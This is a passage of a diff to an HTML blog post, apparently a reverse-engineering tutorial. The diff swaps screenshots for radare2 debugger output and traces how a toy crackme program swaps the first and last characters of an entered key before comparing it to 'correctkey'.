+│     │ │   0x564bd73d5232      4883e801       sub rax, 1
+│     │ │   0x564bd73d5236      c64405e500     mov byte [rbp + rax - 0x1b], 0
+│     │ └─&gt; 0x564bd73d523b      48837df80a     cmp qword [var_8h], 0xa
+│     │ ┌─&lt; 0x564bd73d5240      742a           je 0x564bd73d526c
+│     │ │   0x564bd73d5242      488b05372e..   mov rax, qword [reloc.stderr] ; [0x564bd73d8080:8]=0x7f14d367f680
+│     │ │   0x564bd73d5249      ba0a000000     mov edx, 0xa
+│     │ │   0x564bd73d524e      488d0df30d..   lea rcx, str.Error:_The_key_must_be_exactly__d_characters_long._n ; 0x564bd73d6048 ; "Error: The key must be exactly %d characters long.\n"
+│     │ │   0x564bd73d5255      4889ce         mov rsi, rcx
+│     │ │   0x564bd73d5258      4889c7         mov rdi, rax
+│     │ │   0x564bd73d525b      b800000000     mov eax, 0
+│     │ │   0x564bd73d5260      e81bfeffff     call sym.imp.fprintf    ; int fprintf(FILE *stream, const char *format,   ...)
+│     │ │   0x564bd73d5265      b801000000     mov eax, 1
+│    ┌────&lt; 0x564bd73d526a      eb3c           jmp 0x564bd73d52a8
+│    ││ └─&gt; 0x564bd73d526c      488d45e5       lea rax, [var_1bh]
+│    ││     0x564bd73d5270      4889c6         mov rsi, rax
+│    ││     0x564bd73d5273      488d05020e..   lea rax, str.__You_entered_key:__s_n ; 0x564bd73d607c ; "&gt; You entered key: %s\n"
+│    ││     0x564bd73d527a      4889c7         mov rdi, rax
+│    ││     0x564bd73d527d      b800000000     mov eax, 0
+│    ││     0x564bd73d5282      e8c9fdffff     call sym.imp.printf     ; int printf(const char *format)
+│    ││     0x564bd73d5287      488d45e5       lea rax, [var_1bh]
+│    ││     0x564bd73d528b      4889c7         mov rdi, rax
+│    ││     0x564bd73d528e      e817000000     call sym.modify_key
+│    ││     0x564bd73d5293      488945f0       mov qword [var_10h], rax
+│    ││     0x564bd73d5297      488b45f0       mov rax, qword [var_10h]
+│    ││     0x564bd73d529b      4889c7         mov rdi, rax
+│    ││     0x564bd73d529e      e83b000000     call sym.check_key
+│    ││     0x564bd73d52a3      b800000000     mov eax, 0
+│    ││     ; CODE XREFS from main @ 0x564bd73d5201(x), 0x564bd73d526a(x)
+│    └└───&gt; 0x564bd73d52a8      c9             leave
+└           0x564bd73d52a9      c3             ret</pre>
+                    </div>
                 </div>
                 <p>One variable immediately draws attention: var_1bh address passed to rax then content of memory at this address passed to rdi just before going into the modify_key function. We also see that the check_key function is finally called.</p>
-                <div class="project-image">
-                    <img src="assets/posts/reversing/6.png">
+                <div class="code">
+                    <div class="output">
+                        <pre data-hl="1">│    ││     0x564bd73d5287      488d45e5       lea rax, [var_1bh]
+│    ││     0x564bd73d528b      4889c7         mov rdi, rax
+│    ││     0x564bd73d528e      e817000000     call sym.modify_key
+│    ││     0x564bd73d5293      488945f0       mov qword [var_10h], rax
+│    ││     0x564bd73d5297      488b45f0       mov rax, qword [var_10h]
+│    ││     0x564bd73d529b      4889c7         mov rdi, rax
+│    ││     0x564bd73d529e      e83b000000     call sym.check_key
+│    ││     0x564bd73d52a3      b800000000     mov eax, 0
+│    ││     ; CODE XREFS from main @ 0x564bd73d5201(x), 0x564bd73d526a(x)
+│    └└───&gt; 0x564bd73d52a8      c9             leave
+└           0x564bd73d52a9      c3             ret</pre>
+                    </div>
+                    <div class="command">
+                        <p>[0x564bd73d5199]&gt; db 0x564bd73d5287</p>
+                    </div>
+                    <div class="command">
+                        <p>[0x564bd73d5199]&gt; dc</p>
+                    </div>
+                    <div class="output">
+                        <pre>&gt; Enter the license key: longerpass
+&gt; You entered key: longerpass
+INFO: hit breakpoint at: 0x564bd73d5287</pre>
+                    </div>
+                    <div class="command">
+                        <p>[0x564bd73d5287]&gt; pd</p>
+                    </div>
+                    <div class="output">
+                        <pre>            ;-- rip:
+            0x564bd73d5287 b    488d45e5       lea rax, [var_1bh]
+            0x564bd73d528b      4889c7         mov rdi, rax
+            0x564bd73d528e      e817000000     call sym.modify_key
+            0x564bd73d5293      488945f0       mov qword [var_10h], rax
+            0x564bd73d5297      488b45f0       mov rax, qword [var_10h]
+            0x564bd73d529b      4889c7         mov rdi, rax
+            0x564bd73d529e      e83b000000     call sym.check_key
+            0x564bd73d52a3      b800000000     mov eax, 0
+            ; CODE XREFS from main @ 0x564bd73d5201(x), 0x564bd73d526a(x)
+            0x564bd73d52a8      c9             leave
+            0x564bd73d52a9      c3             ret</pre>
+                    </div>
                 </div>
                 <p>Let’s break this line to observe the registers and find out if our assumptions were correct. (var_1bh would contain the string that we passed to the program).</p>
-                <div class="project-image">
-                    <img src="assets/posts/reversing/7.png">
+                <div class="code">
+                    <div class="command">
+                        <p>[0x564bd73d5287]&gt; ds</p>
+                    </div>
+                    <div class="command">
+                        <p>[0x564bd73d5287]&gt; dr</p>
+                    </div>
+                    <div class="output">
+                        <pre data-hl="1">rax = 0x7fffd45efa75
+rbx = 0x7fffd45efba8
+rcx = 0x00000000
+rdx = 0x00000000
+r8 = 0x00000000
+r9 = 0x00000073
+r10 = 0x00000000
+r11 = 0x00000202
+r12 = 0x00000000
+r13 = 0x7fffd45efbb8
+r14 = 0x564bd73d7dd8
+r15 = 0x7f14d36d6020
+rsi = 0x564bfcdcb2a0
+rdi = 0x7fffd45ef500
+rsp = 0x7fffd45efa60
+rbp = 0x7fffd45efa90
+rip = 0x564bd73d528b
+rflags = 0x00000202
+orax = 0xffffffffffffffff</pre>
+                    </div>
                 </div>
                 <p>An address has been passed to the rax register. Probably the one where reside our key entered.</p>
-                <div class="project-image">
-                    <img src="assets/posts/reversing/8.png">
+                <div class="code">
+                    <div class="command">
+                        <p>[0x564bd73d5287]&gt; x @ 0x7fffd45efa75</p>
+                    </div>
+                    <div class="output">
+                        <pre data-hl="2">- offset -       7576 7778 797A 7B7C 7D7E 7F80 8182 8384  56789ABCDEF01234
+0x7fffd45efa75  6c6f 6e67 6572 7061 7373 0000 0000 0000  longerpass......
+0x7fffd45efa85  0000 000a 0000 0000 0000 0001 0000 0000  ................
+0x7fffd45efa95  0000 004a 324d d314 7f00 0090 fb5e d4ff  ...J2M.......^..
+0x7fffd45efaa5  7f00 0099 513d d74b 5600 0040 403d d701  ....Q=.KV..@@=..
+0x7fffd45efab5  0000 00a8 fb5e d4ff 7f00 00a8 fb5e d4ff  .....^.......^..
+0x7fffd45efac5  7f00 00dd f4b3 05cb 10ec 6f00 0000 0000  ..........o.....
+0x7fffd45efad5  0000 00b8 fb5e d4ff 7f00 00d8 7d3d d74b  .....^......}=.K
+0x7fffd45efae5  5600 0020 606d d314 7f00 00dd f4f1 f076  V.. `m.........v
+0x7fffd45efaf5  b813 90dd f4b5 6151 b6c5 9100 0000 0000  ......aQ........
+0x7fffd45efb05  0000 0000 0000 0000 0000 0000 0000 0000  ................
+0x7fffd45efb15  0000 00a8 fb5e d4ff 7f00 00a8 fb5e d4ff  .....^.......^..
+0x7fffd45efb25  7f00 0000 14ba 17b2 555e af0d 0000 0000  ........U^......
+0x7fffd45efb35  0000 0005 334d d314 7f00 0099 513d d74b  ....3M......Q=.K
+0x7fffd45efb45  5600 00d8 7d3d d74b 5600 0000 0000 0000  V...}=.KV.......
+0x7fffd45efb55  0000 0000 0000 0000 0000 0000 0000 0000  ................
+0x7fffd45efb65  0000 00b0 503d d74b 5600 00a0 fb5e d4ff  ....P=.KV....^..</pre>
+                    </div>
                 </div>
                 <p>By analyzing the content of this address we were right: our string is there!</p>
-                <div class="project-image">
-                    <img src="assets/posts/reversing/9.png">
+                <div class="code">
+                    <div class="command">
+                        <p>[0x564bd73d5287]&gt; db 0x564bd73d528e</p>
+                    </div>
+                    <div class="command">
+                        <p>[0x564bd73d5287]&gt; dc</p>
+                    </div>
+                    <div class="output">
+                        <pre>INFO: hit breakpoint at: 0x564bd73d528e</pre>
+                    </div>
+                    <div class="command">
+                        <p>[0x564bd73d5287]&gt; pd</p>
+                    </div>
+                    <div class="output">
+                        <pre data-hl="4">│           0x564bd73d5287 b    488d45e5       lea rax, [var_1bh]
+│           0x564bd73d528b      4889c7         mov rdi, rax
+│           ;-- rip:
+│           0x564bd73d528e b    e817000000     call sym.modify_key
+│           0x564bd73d5293      488945f0       mov qword [var_10h], rax</pre>
+                    </div>
                 </div>
                 <p>We will now break to the function modify_key and step into.</p>
-                <div class="project-image">
-                    <img src="assets/posts/reversing/10.png">
+                <div class="code">
+                    <div class="command">
+                        <p>[0x564bd73d5287]&gt; ds</p>
+                    </div>
+                    <div class="command">
+                        <p>[0x564bd73d5287]&gt; pd</p>
+                    </div>
+                    <div class="output">
+                        <pre data-hl="14">│           0x564bd73d5287 b    488d45e5       lea rax, [var_1bh]
+│           0x564bd73d528b      4889c7         mov rdi, rax
+│           0x564bd73d528e b    e817000000     call sym.modify_key
+│           0x564bd73d5293      488945f0       mov qword [var_10h], rax
+│           0x564bd73d5297      488b45f0       mov rax, qword [var_10h]
+│           0x564bd73d529b      4889c7         mov rdi, rax
+│           0x564bd73d529e      e83b000000     call sym.check_key
+│           0x564bd73d52a3      b800000000     mov eax, 0
+│           ; CODE XREFS from main @ 0x564bd73d5201(x), 0x564bd73d526a(x)
+│           0x564bd73d52a8      c9             leave
+└           0x564bd73d52a9      c3             ret
+            ;-- rip:
+            ; CALL XREF from main @ 0x564bd73d528e(x)
+┌ 52: sym.modify_key (int64_t arg1);
+│ `- args(rdi) vars(2:sp[0x9..0x20])
+│           0x564bd73d52aa      55             push rbp
+│           0x564bd73d52ab      4889e5         mov rbp, rsp
+│           0x564bd73d52ae      48897de8       mov qword [var_18h], rdi ; arg1
+│           0x564bd73d52b2      488b45e8       mov rax, qword [var_18h]
+│           0x564bd73d52b6      0fb600         movzx eax, byte [rax]
+│           0x564bd73d52b9      8845ff         mov byte [var_1h], al
+│           0x564bd73d52bc      488b45e8       mov rax, qword [var_18h]
+│           0x564bd73d52c0      0fb65009       movzx edx, byte [rax + 9]
+│           0x564bd73d52c4      488b45e8       mov rax, qword [var_18h]
+│           0x564bd73d52c8      8810           mov byte [rax], dl
+│           0x564bd73d52ca      488b45e8       mov rax, qword [var_18h]
+│           0x564bd73d52ce      488d5009       lea rdx, [rax + 9]
+│           0x564bd73d52d2      0fb645ff       movzx eax, byte [var_1h]
+│           0x564bd73d52d6      8802           mov byte [rdx], al
+│           0x564bd73d52d8      488b45e8       mov rax, qword [var_18h]
+│           0x564bd73d52dc      5d             pop rbp
+└           0x564bd73d52dd      c3             ret</pre>
+                    </div>
                 </div>
                 <p>We can now hit 'ds' to step into the modify_key function.</p>
-                <div class="project-image">
-                    <img src="assets/posts/reversing/11.png">
+                <div class="code">
+                    <div class="output">
+                        <pre data-hl="1,2">│           0x564bd73d52ae      48897de8       mov qword [var_18h], rdi ; arg1
+│           0x564bd73d52b2      488b45e8       mov rax, qword [var_18h]
+│           0x564bd73d52b6      0fb600         movzx eax, byte [rax]
+│           0x564bd73d52b9      8845ff         mov byte [var_1h], al
+│           0x564bd73d52bc      488b45e8       mov rax, qword [var_18h]
+│           0x564bd73d52c0      0fb65009       movzx edx, byte [rax + 9]
+│           0x564bd73d52c4      488b45e8       mov rax, qword [var_18h]
+│           0x564bd73d52c8      8810           mov byte [rax], dl
+│           0x564bd73d52ca      488b45e8       mov rax, qword [var_18h]
+│           0x564bd73d52ce      488d5009       lea rdx, [rax + 9]
+│           0x564bd73d52d2      0fb645ff       movzx eax, byte [var_1h]
+│           0x564bd73d52d6      8802           mov byte [rdx], al
+│           0x564bd73d52d8      488b45e8       mov rax, qword [var_18h]
+│           0x564bd73d52dc      5d             pop rbp
+└           0x564bd73d52dd      c3             ret</pre>
+                    </div>
                 </div>
                 <p>It seems that our string is passed into the variable var_18h. And then this variable is passed into rax.</p>
-                <div class="project-image">
-                    <img src="assets/posts/reversing/12.png">
+                <div class="code">
+                    <div class="output">
+                        <pre data-hl="1">│           0x564bd73d52b9      8845ff         mov byte [var_1h], al</pre>
+                    </div>
                 </div>
                 <p>By then we see that a byte will be stored in var_1h so this must be a byte to the address containing our string.</p>
-                <div class="project-image">
-                    <img src="assets/posts/reversing/13.png">
+                <div class="code">
+                    <div class="command">
+                        <p>[0x564bd73d5287]&gt; dr</p>
+                    </div>
+                    <div class="output">
+                        <pre data-hl="1">rax = 0x0000006c
+rbx = 0x7fffd45efba8
+rcx = 0x00000000
+rdx = 0x00000000
+r8 = 0x00000000
+r9 = 0x00000073
+r10 = 0x00000000
+r11 = 0x00000202
+r12 = 0x00000000
+r13 = 0x7fffd45efbb8
+r14 = 0x564bd73d7dd8
+r15 = 0x7f14d36d6020
+rsi = 0x564bfcdcb2a0
+rdi = 0x7fffd45efa75
+rsp = 0x7fffd45efa50
+rbp = 0x7fffd45efa50
+rip = 0x564bd73d52bc
+rflags = 0x00000202
+orax = 0xffffffffffffffff</pre>
+                    </div>
                 </div>
                 <p>The byte at this address was stored in rax let's verify using memory analysis.</p>
-                <div class="project-image">
-                    <img src="assets/posts/reversing/14.png">
+                <div class="code">
+                    <div class="command">
+                        <p>[0x564bd73d5287]&gt; x @ 0x7fffd45efa75</p>
+                    </div>
+                    <div class="output">
+                        <pre data-hl="2">- offset -       7576 7778 797A 7B7C 7D7E 7F80 8182 8384  56789ABCDEF01234
+0x7fffd45efa75  6c6f 6e67 6572 7061 7373 0000 0000 0000  longerpass......
+0x7fffd45efa85  0000 000a 0000 0000 0000 0001 0000 0000  ................
+0x7fffd45efa95  0000 004a 324d d314 7f00 0090 fb5e d4ff  ...J2M.......^..
+0x7fffd45efaa5  7f00 0099 513d d74b 5600 0040 403d d701  ....Q=.KV..@@=..
+0x7fffd45efab5  0000 00a8 fb5e d4ff 7f00 00a8 fb5e d4ff  .....^.......^..
+0x7fffd45efac5  7f00 00dd f4b3 05cb 10ec 6f00 0000 0000  ..........o.....
+0x7fffd45efad5  0000 00b8 fb5e d4ff 7f00 00d8 7d3d d74b  .....^......}=.K
+0x7fffd45efae5  5600 0020 606d d314 7f00 00dd f4f1 f076  V.. `m.........v
+0x7fffd45efaf5  b813 90dd f4b5 6151 b6c5 9100 0000 0000  ......aQ........
+0x7fffd45efb05  0000 0000 0000 0000 0000 0000 0000 0000  ................
+0x7fffd45efb15  0000 00a8 fb5e d4ff 7f00 00a8 fb5e d4ff  .....^.......^..
+0x7fffd45efb25  7f00 0000 14ba 17b2 555e af0d 0000 0000  ........U^......
+0x7fffd45efb35  0000 0005 334d d314 7f00 0099 513d d74b  ....3M......Q=.K
+0x7fffd45efb45  5600 00d8 7d3d d74b 5600 0000 0000 0000  V...}=.KV.......
+0x7fffd45efb55  0000 0000 0000 0000 0000 0000 0000 0000  ................
+0x7fffd45efb65  0000 00b0 503d d74b 5600 00a0 fb5e d4ff  ....P=.KV....^..</pre>
+                    </div>
                 </div>
                 <p>Based on assembly instructions we can see that 0x6c 'l' is the byte who moved to var_1h.</p>
-                <div class="project-image">
-                    <img src="assets/posts/reversing/15.png">
+                <div class="code">
+                    <div class="command">
+                        <p>asx@cortex:~$ rax2 0x6c</p>
+                    </div>
+                    <div class="output">
+                        <pre>108</pre>
+                    </div>
+                    <div class="command">
+                        <p>asx@cortex:~$ man ascii | grep 108</p>
+                    </div>
+                    <div class="output">
+                        <pre data-hl="2">grotty:&lt;standard input&gt; (&lt;standard input&gt;):1580: character above first line discarded
+       054   44    2C    ,                         │ 154   108   6C    l</pre>
+                    </div>
                 </div>
                 <p>Using some command line linux tools, we can verify our suppositions: 0x6c -> 108 -> l</p>
-                <div class="project-image">
-                    <img src="assets/posts/reversing/16.png">
+                <div class="code">
+                    <div class="output">
+                        <pre data-hl="1">│           0x564bd73d52b6      0fb600         movzx eax, byte [rax]</pre>
+                    </div>
                 </div>
                 <p>This instruction will zero out the eax register.</p>
-                <div class="project-image">
-                    <img src="assets/posts/reversing/17.png">
+                <div class="code">
+                    <div class="output">
+                        <pre data-hl="3">│           0x564bd73d52b9      8845ff         mov byte [var_1h], al
+│           0x564bd73d52bc      488b45e8       mov rax, qword [var_18h]
+│           0x564bd73d52c0      0fb65009       movzx edx, byte [rax + 9]
+│           ;-- rip:
+│           0x564bd73d52c4      488b45e8       mov rax, qword [var_18h]
+│           0x564bd73d52c8      8810           mov byte [rax], dl
+│           0x564bd73d52ca      488b45e8       mov rax, qword [var_18h]
+│           0x564bd73d52ce      488d5009       lea rdx, [rax + 9]
+│           0x564bd73d52d2      0fb645ff       movzx eax, byte [var_1h]
+│           0x564bd73d52d6      8802           mov byte [rdx], al
+│           0x564bd73d52d8      488b45e8       mov rax, qword [var_18h]
+│           0x564bd73d52dc      5d             pop rbp
+└           0x564bd73d52dd      c3             ret</pre>
+                    </div>
                 </div>
                 <p>The byte located at address rax+9 will then be moved into the edx register zero out the rest.</p>
-                <div class="project-image">
-                    <img src="assets/posts/reversing/18.png">
+                <div class="code">
+                    <div class="command">
+                        <p>asx@cortex:~/reversing$ calc 0x7fffd45efa75 + 9</p>
+                    </div>
+                    <div class="output">
+                        <pre data-hl="1">0x7fffd45efa7e</pre>
+                    </div>
                 </div>
                 <p>Let’s calculate this address. (calc program is a homemade tool and can be downloaded here <a href="https://github.com/webRemi/hexaCalc">HexaCalc</a>).</p>
-                <div class="project-image">
-                    <img src="assets/posts/reversing/19.png">
+                <div class="code">
+                    <div class="command">
+                        <p>[0x564bd73d5287]&gt; x @ 0x7fffd45efa75</p>
+                    </div>
+                    <div class="output">
+                        <pre data-hl="2">- offset -       7576 7778 797A 7B7C 7D7E 7F80 8182 8384  56789ABCDEF01234
+0x7fffd45efa75  6c6f 6e67 6572 7061 7373 0000 0000 0000  longerpass......
+0x7fffd45efa85  0000 000a 0000 0000 0000 0001 0000 0000  ................
+0x7fffd45efa95  0000 004a 324d d314 7f00 0090 fb5e d4ff  ...J2M.......^..
+0x7fffd45efaa5  7f00 0099 513d d74b 5600 0040 403d d701  ....Q=.KV..@@=..
+0x7fffd45efab5  0000 00a8 fb5e d4ff 7f00 00a8 fb5e d4ff  .....^.......^..
+0x7fffd45efac5  7f00 00dd f4b3 05cb 10ec 6f00 0000 0000  ..........o.....
+0x7fffd45efad5  0000 00b8 fb5e d4ff 7f00 00d8 7d3d d74b  .....^......}=.K
+0x7fffd45efae5  5600 0020 606d d314 7f00 00dd f4f1 f076  V.. `m.........v
+0x7fffd45efaf5  b813 90dd f4b5 6151 b6c5 9100 0000 0000  ......aQ........
+0x7fffd45efb05  0000 0000 0000 0000 0000 0000 0000 0000  ................
+0x7fffd45efb15  0000 00a8 fb5e d4ff 7f00 00a8 fb5e d4ff  .....^.......^..
+0x7fffd45efb25  7f00 0000 14ba 17b2 555e af0d 0000 0000  ........U^......
+0x7fffd45efb35  0000 0005 334d d314 7f00 0099 513d d74b  ....3M......Q=.K
+0x7fffd45efb45  5600 00d8 7d3d d74b 5600 0000 0000 0000  V...}=.KV.......
+0x7fffd45efb55  0000 0000 0000 0000 0000 0000 0000 0000  ................
+0x7fffd45efb65  0000 00b0 503d d74b 5600 00a0 fb5e d4ff  ....P=.KV....^..</pre>
+                    </div>
                 </div>
                 <p>By analyzing this address we find that the byte 0x73 (letter s) will be moved in the edx register.</p>
-                <div class="project-image">
-                    <img src="assets/posts/reversing/20.png">
+                <div class="code">
+                    <div class="command">
+                        <p>[0x564bd73d5287]&gt; dr</p>
+                    </div>
+                    <div class="output">
+                        <pre data-hl="4">rax = 0x7fffd45efa75
+rbx = 0x7fffd45efba8
+rcx = 0x00000000
+rdx = 0x00000073
+r8 = 0x00000000
+r9 = 0x00000073
+r10 = 0x00000000
+r11 = 0x00000202
+r12 = 0x00000000
+r13 = 0x7fffd45efbb8
+r14 = 0x564bd73d7dd8
+r15 = 0x7f14d36d6020
+rsi = 0x564bfcdcb2a0
+rdi = 0x7fffd45efa75
+rsp = 0x7fffd45efa50
+rbp = 0x7fffd45efa50
+rip = 0x564bd73d52c4
+rflags = 0x00000202
+orax = 0xffffffffffffffff</pre>
+                    </div>
                 </div>
                 <p>Rdx contains the letter s (0x73).</p>
-                <div class="project-image">
-                    <img src="assets/posts/reversing/21.png">
+                <div class="code">
+                    <div class="command">
+                        <p>asx@cortex:~/reversing$ man ascii | grep 115</p>
+                    </div>
+                    <div class="output">
+                        <pre data-hl="3">grotty:&lt;standard input&gt; (&lt;standard input&gt;):1580: character above first line discarded
+       015   13    0D    CR  '\r' (carriage ret)   │ 115   77    4D    M
+       063   51    33    3                         │ 163   115   73    s</pre>
+                    </div>
                 </div>
                 <p>Let’s use the command line tools again: We can observe that 0x73 -> 115 -> s.</p>
-                <div class="project-image">
-                    <img src="assets/posts/reversing/22.png">
+                <div class="code">
+                    <div class="command">
+                        <p>[0x564bd73d52c8]&gt; pd</p>
+                    </div>
+                    <div class="output">
+                        <pre data-hl="1">│           0x564bd73d52c8      8810           mov byte [rax], dl
+│           ;-- rip:
+│           0x564bd73d52ca      488b45e8       mov rax, qword [var_18h]
+│           0x564bd73d52ce      488d5009       lea rdx, [rax + 9]
+│           0x564bd73d52d2      0fb645ff       movzx eax, byte [var_1h]
+│           0x564bd73d52d6      8802           mov byte [rdx], al
+│           0x564bd73d52d8      488b45e8       mov rax, qword [var_18h]
+│           0x564bd73d52dc      5d             pop rbp
+└           0x564bd73d52dd      c3             ret</pre>
+                    </div>
                 </div>
                 <p>It will now write to the place of the address in rax the byte contained in rdx. By doing that the letter s will be written in the memory where was the letter l.</p>
-                <div class="project-image">
-                    <img src="assets/posts/reversing/23.png">
+                <div class="code">
+                    <div class="command">
+                        <p>[0x564bd73d52c8]&gt; x @ 0x7fffd45efa75</p>
+                    </div>
+                    <div class="output">
+                        <pre data-hl="2">- offset -       7576 7778 797A 7B7C 7D7E 7F80 8182 8384  56789ABCDEF01234
+0x7fffd45efa75  736f 6e67 6572 7061 7373 0000 0000 0000  songerpass......
+0x7fffd45efa85  0000 000a 0000 0000 0000 0001 0000 0000  ................
+0x7fffd45efa95  0000 004a 324d d314 7f00 0090 fb5e d4ff  ...J2M.......^..
+0x7fffd45efaa5  7f00 0099 513d d74b 5600 0040 403d d701  ....Q=.KV..@@=..
+0x7fffd45efab5  0000 00a8 fb5e d4ff 7f00 00a8 fb5e d4ff  .....^.......^..
+0x7fffd45efac5  7f00 00dd f4b3 05cb 10ec 6f00 0000 0000  ..........o.....
+0x7fffd45efad5  0000 00b8 fb5e d4ff 7f00 00d8 7d3d d74b  .....^......}=.K
+0x7fffd45efae5  5600 0020 606d d314 7f00 00dd f4f1 f076  V.. `m.........v
+0x7fffd45efaf5  b813 90dd f4b5 6151 b6c5 9100 0000 0000  ......aQ........
+0x7fffd45efb05  0000 0000 0000 0000 0000 0000 0000 0000  ................
+0x7fffd45efb15  0000 00a8 fb5e d4ff 7f00 00a8 fb5e d4ff  .....^.......^..
+0x7fffd45efb25  7f00 0000 14ba 17b2 555e af0d 0000 0000  ........U^......
+0x7fffd45efb35  0000 0005 334d d314 7f00 0099 513d d74b  ....3M......Q=.K
+0x7fffd45efb45  5600 00d8 7d3d d74b 5600 0000 0000 0000  V...}=.KV.......
+0x7fffd45efb55  0000 0000 0000 0000 0000 0000 0000 0000  ................
+0x7fffd45efb65  0000 00b0 503d d74b 5600 00a0 fb5e d4ff  ....P=.KV....^..</pre>
+                    </div>
                 </div>
                 <p>Our doubts were comfirmed, the letter 'l' was replaced by the letter 's'. Our key has therefore been modified!</p>
-                <div class="project-image">
-                    <img src="assets/posts/reversing/24.png">
+                <div class="code">
+                    <div class="command">
+                        <p>[0x564bd73d52c8]&gt; pd</p>
+                    </div>
+                    <div class="output">
+                        <pre data-hl="4">│           0x564bd73d52c8      8810           mov byte [rax], dl
+│           0x564bd73d52ca      488b45e8       mov rax, qword [var_18h]
+│           0x564bd73d52ce      488d5009       lea rdx, [rax + 9]
+│           0x564bd73d52d2      0fb645ff       movzx eax, byte [var_1h]
+│           ;-- rip:
+│           0x564bd73d52d6      8802           mov byte [rdx], al
+│           0x564bd73d52d8      488b45e8       mov rax, qword [var_18h]
+│           0x564bd73d52dc      5d             pop rbp
+└           0x564bd73d52dd      c3             ret</pre>
+                    </div>
                 </div>
                 <p>It will now use 'lea' instruction to load in rdx the address of rax+9 who corresponds to the end of our key. (Address 0x7fffd45efa7e) in rdx. It will then place the value of the variable var_1h in the register rax. Remember, this variable contains our letter 'l' (0x6c). Rdx containing the address of our last letter. The byte in the rax register (0x6c) will be written to the address contained in rdx.</p>
-                <div class="project-image">
-                    <img src="assets/posts/reversing/25.png">
+                <div class="code">
+                    <div class="command">
+                        <p>[0x564bd73d52c8]&gt; pd</p>
+                    </div>
+                    <div class="output">
+                        <pre data-hl="6">│           0x564bd73d52c8      8810           mov byte [rax], dl
+│           0x564bd73d52ca      488b45e8       mov rax, qword [var_18h]
+│           0x564bd73d52ce      488d5009       lea rdx, [rax + 9]
+│           0x564bd73d52d2      0fb645ff       movzx eax, byte [var_1h]
+│           0x564bd73d52d6      8802           mov byte [rdx], al
+│           0x564bd73d52d8      488b45e8       mov rax, qword [var_18h]
+│           ;-- rip:
+│           0x564bd73d52dc      5d             pop rbp
+└           0x564bd73d52dd      c3             ret</pre>
+                    </div>
                 </div>
                 <p>We can also see that the address will be restored and contained in rax.</p>
-                <div class="project-image">
-                    <img src="assets/posts/reversing/27.png">
+                <div class="code">
+                    <div class="command">
+                        <p>[0x564bd73d52c8]&gt; x @ 0x7fffd45efa75</p>
+                    </div>
+                    <div class="output">
+                        <pre data-hl="2">- offset -       7576 7778 797A 7B7C 7D7E 7F80 8182 8384  56789ABCDEF01234
+0x7fffd45efa75  736f 6e67 6572 7061 736c 0000 0000 0000  songerpasl......
+0x7fffd45efa85  0000 000a 0000 0000 0000 0001 0000 0000  ................
+0x7fffd45efa95  0000 004a 324d d314 7f00 0090 fb5e d4ff  ...J2M.......^..
+0x7fffd45efaa5  7f00 0099 513d d74b 5600 0040 403d d701  ....Q=.KV..@@=..
+0x7fffd45efab5  0000 00a8 fb5e d4ff 7f00 00a8 fb5e d4ff  .....^.......^..
+0x7fffd45efac5  7f00 00dd f4b3 05cb 10ec 6f00 0000 0000  ..........o.....
+0x7fffd45efad5  0000 00b8 fb5e d4ff 7f00 00d8 7d3d d74b  .....^......}=.K
+0x7fffd45efae5  5600 0020 606d d314 7f00 00dd f4f1 f076  V.. `m.........v
+0x7fffd45efaf5  b813 90dd f4b5 6151 b6c5 9100 0000 0000  ......aQ........
+0x7fffd45efb05  0000 0000 0000 0000 0000 0000 0000 0000  ................
+0x7fffd45efb15  0000 00a8 fb5e d4ff 7f00 00a8 fb5e d4ff  .....^.......^..
+0x7fffd45efb25  7f00 0000 14ba 17b2 555e af0d 0000 0000  ........U^......
+0x7fffd45efb35  0000 0005 334d d314 7f00 0099 513d d74b  ....3M......Q=.K
+0x7fffd45efb45  5600 00d8 7d3d d74b 5600 0000 0000 0000  V...}=.KV.......
+0x7fffd45efb55  0000 0000 0000 0000 0000 0000 0000 0000  ................
+0x7fffd45efb65  0000 00b0 503d d74b 5600 00a0 fb5e d4ff  ....P=.KV....^..</pre>
+                    </div>
                 </div>
                 <p>By observing the memory of the address now contained in rax. We see that the last letter is a 'l' (0x6c). We find that the first and last letter of our word have been exchanged!</p>
-                <div class="project-image">
-                    <img src="assets/posts/reversing/28.png">
+                <div class="code">
+                    <div class="command">
+                        <p>[0x564bd73d52c8]&gt; db 0x564bd73d52de</p>
+                    </div>
+                    <div class="command">
+                        <p>[0x564bd73d52c8]&gt; dc</p>
+                    </div>
+                    <div class="output">
+                        <pre>INFO: hit breakpoint at: 0x564bd73d52de</pre>
+                    </div>
+                    <div class="command">
+                        <p>[0x564bd73d52c8]&gt; pd</p>
+                    </div>
+                    <div class="output">
+                        <pre data-hl="13">│           0x564bd73d52c8      8810           mov byte [rax], dl
+│           0x564bd73d52ca      488b45e8       mov rax, qword [var_18h]
+│           0x564bd73d52ce      488d5009       lea rdx, [rax + 9]
+│           0x564bd73d52d2      0fb645ff       movzx eax, byte [var_1h]
+│           0x564bd73d52d6      8802           mov byte [rdx], al
+│           0x564bd73d52d8      488b45e8       mov rax, qword [var_18h]
+│           0x564bd73d52dc      5d             pop rbp
+└           0x564bd73d52dd      c3             ret
+            ;-- rip:
+            ; CALL XREF from main @ 0x564bd73d529e(x)
+┌ 73: sym.check_key (int64_t arg1);
+│ `- args(rdi) vars(1:sp[0x10..0x10])
+│           0x564bd73d52de b    55             push rbp
+│           0x564bd73d52df      4889e5         mov rbp, rsp
+│           0x564bd73d52e2      4883ec10       sub rsp, 0x10
+│           0x564bd73d52e6      48897df8       mov qword [var_8h], rdi ; arg1
+│           0x564bd73d52ea      488b45f8       mov rax, qword [var_8h]
+│           0x564bd73d52ee      488d159e0d..   lea rdx, str.correctkey ; 0x564bd73d6093 ; "correctkey"
+│           0x564bd73d52f5      4889d6         mov rsi, rdx
+│           0x564bd73d52f8      4889c7         mov rdi, rax
+│           0x564bd73d52fb      e870fdffff     call sym.imp.strcmp     ; int strcmp(const char *s1, const char *s2)
+│           0x564bd73d5300      85c0           test eax, eax
+│       ┌─&lt; 0x564bd73d5302      7511           jne 0x564bd73d5315
+│       │   0x564bd73d5304      488d05930d..   lea rax, str.__Correct  ; 0x564bd73d609e ; "&gt; Correct"
+│       │   0x564bd73d530b      4889c7         mov rdi, rax
+│       │   0x564bd73d530e      e81dfdffff     call sym.imp.puts       ; int puts(const char *s)
+│      ┌──&lt; 0x564bd73d5313      eb0f           jmp 0x564bd73d5324
+│      │└─&gt; 0x564bd73d5315      488d058c0d..   lea rax, str.__Incorrect ; 0x564bd73d60a8 ; "&gt; Incorrect"
+│      │    0x564bd73d531c      4889c7         mov rdi, rax
+│      │    0x564bd73d531f      e80cfdffff     call sym.imp.puts       ; int puts(const char *s)
